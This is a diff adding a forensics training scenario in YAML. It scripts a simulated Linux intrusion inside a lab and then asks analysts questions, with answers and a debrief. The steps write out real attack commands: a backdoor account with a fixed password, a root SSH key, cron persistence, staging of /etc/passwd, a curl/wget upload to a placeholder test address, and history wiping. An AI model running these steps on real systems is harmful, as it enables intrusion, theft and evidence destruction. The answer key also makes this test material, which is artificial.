@@ -1,0 +1,153 @@
+id: linux-intrusion-artifacts
+title: Linux intrusion and persistence
+difficulty: intro
+tags: [linux, persistence, dfir]
+description: >
+  An intruder with root on a Linux server creates a backdoor account, drops a tool in a hidden
+  folder, persists through cron and an SSH key, stages a copy of account files for theft, tries
+  to send it out and clears root's shell history. Everything is played by script inside the
+  machine; nothing leaves the lab. Best on a machine running the linux-ir-baseline pack, so
+  auditd still has the commands after the history is wiped.
+slots:
+  victim:
+    description: The compromised Linux server
+    os_family: linux
+    types: [server, target, workstation, database]
+params:
+  backdoor_user: {type: first_name, suffix: "_svc", description: name of the backdoor account}
+  tool_dir: {type: word, prefix: "."}
+  tool_name: {type: word, suffix: "d"}
+  cron_name: {type: word, prefix: "sys-"}
+  key_comment: {type: first_name, suffix: "@build"}
+  key_material: {type: hex, length: 43}
+  archive: {type: word, suffix: "-bak"}
+  exfil_ip: {type: test_ip}
+  exfil_port: {type: choice, values: ["8443", "4443", "9443", "7443"]}
+briefing: >
+  At around the start of this exercise, the monitoring team noticed unusual activity on
+  {{ victim.hostname }} ({{ victim.ip }}). Investigate the machine and answer the questions.
+steps:
+  - at: "+0"
+    name: Intruder looks around
+    host: victim
+    do: exec
+    technique: T1082
+    with:
+      command: |
+        id; uname -a; cat /etc/os-release | head -2
+        ls -la /root /home 2>/dev/null | head -20
+  - at: "+1m"
+    name: Creates a backdoor account
+    host: victim
+    do: exec
+    technique: T1136.001
+    with:
+      command: |
+        if command -v useradd >/dev/null 2>&1; then useradd -m -s /bin/sh {{ backdoor_user }} 2>/dev/null || true
+        else adduser -D -s /bin/sh {{ backdoor_user }} 2>/dev/null || true; fi
+        echo '{{ backdoor_user }}:Winter2024!' | chpasswd
+        id {{ backdoor_user }}
+    expect_regex: "uid="
+  - at: "+2m"
+    name: Drops a tool in a hidden folder
+    host: victim
+    do: write_file
+    technique: T1564.001
+    with:
+      path: "/var/tmp/{{ tool_dir }}/{{ tool_name }}"
+      mode: "0755"
+      content: |
+        #!/bin/sh
+        # lab simulant: does nothing but leave a trace
+        echo "$(date -u +%FT%TZ) {{ tool_name }} beacon {{ exfil_ip }}:{{ exfil_port }}" >> /var/tmp/{{ tool_dir }}/.log
+  - at: "+3m"
+    name: Persists through cron
+    host: victim
+    do: write_file
+    technique: T1053.003
+    with:
+      path: "/etc/cron.d/{{ cron_name }}"
+      content: |
+        */10 * * * * root /var/tmp/{{ tool_dir }}/{{ tool_name }} >/dev/null 2>&1
+  - at: "+4m"
+    name: Adds an SSH key for root
+    host: victim
+    do: exec
+    technique: T1098.004
+    with:
+      command: |
+        mkdir -p /root/.ssh && chmod 700 /root/.ssh
+        echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAI{{ key_material }} {{ key_comment }}' >> /root/.ssh/authorized_keys
+        chmod 600 /root/.ssh/authorized_keys && tail -1 /root/.ssh/authorized_keys
+  - at: "+5m"
+    name: Stages account files
+    host: victim
+    do: exec
+    technique: T1560.001
+    with:
+      command: |
+        tar czf /var/tmp/{{ tool_dir }}/{{ archive }}.tgz /etc/passwd /etc/group /etc/hostname 2>/dev/null
+        ls -l /var/tmp/{{ tool_dir }}/{{ archive }}.tgz
+  - at: "+6m"
+    name: Tries to send it out
+    host: victim
+    do: exec
+    technique: T1048
+    continue_on_error: true
+    timeout: 20
+    with:
+      command: |
+        # The destination is a documentation address (RFC 5737): the attempt fails, the evidence stays.
+        curl -s -m 5 -X POST --data-binary @/var/tmp/{{ tool_dir }}/{{ archive }}.tgz http://{{ exfil_ip }}:{{ exfil_port }}/upload \
+          || wget -q -T 5 -O /dev/null --post-file=/var/tmp/{{ tool_dir }}/{{ archive }}.tgz http://{{ exfil_ip }}:{{ exfil_port }}/upload \
+          || echo "upload to {{ exfil_ip }}:{{ exfil_port }} failed (expected)"
+  - at: "+7m"
+    name: Clears root's shell history
+    host: victim
+    do: exec
+    technique: T1070.003
+    with:
+      command: |
+        : > /root/.bash_history 2>/dev/null; echo cleared
+  - at: "+7m"
+    name: Tell the analysts
+    do: inject
+    with:
+      text: "Monitoring: unusual outbound attempt from {{ victim.hostname }} to an address on port {{ exfil_port }}. Please investigate."
+questions:
+  - id: backdoor_user
+    text: Which account did the intruder create?
+    answer: "{{ backdoor_user }}"
+    points: 2
+  - id: tool_path
+    text: What is the full path of the tool the intruder dropped?
+    answer: "/var/tmp/{{ tool_dir }}/{{ tool_name }}"
+    points: 2
+  - id: cron_file
+    text: Which file gives the intruder persistence through cron?
+    answer: "/etc/cron.d/{{ cron_name }}"
+    points: 2
+  - id: ssh_key
+    text: What is the comment on the SSH key the intruder added for root?
+    answer: "{{ key_comment }}"
+    points: 1
+  - id: archive
+    text: What is the name of the archive the intruder staged?
+    answer: "{{ archive }}.tgz"
+    accept: ["(/var/tmp/{{ tool_dir | replace('.', '\\\\.') }}/)?{{ archive }}\\.tgz"]
+    points: 1
+  - id: exfil
+    text: Where did the intruder try to send it (IP and port)?
+    answer: "{{ exfil_ip }}:{{ exfil_port }}"
+    accept: ["{{ exfil_ip | replace('.', '\\\\.') }}[: ,/]+(port )?{{ exfil_port }}"]
+    points: 2
+  - id: history
+    text: Root's shell history was cleared. Which log on this machine still shows the commands that were run?
+    answer: auditd
+    accept: [".*audit.*", "ausearch.*"]
+    points: 1
+debrief: >
+  Persistence: account {{ backdoor_user }}, cron file /etc/cron.d/{{ cron_name }} and an SSH key
+  ({{ key_comment }}). The tool at /var/tmp/{{ tool_dir }}/{{ tool_name }} and the archive
+  {{ archive }}.tgz sit in a hidden folder. Clearing ~/.bash_history does not touch auditd
+  (ausearch -k labforge_exec) or the journal.
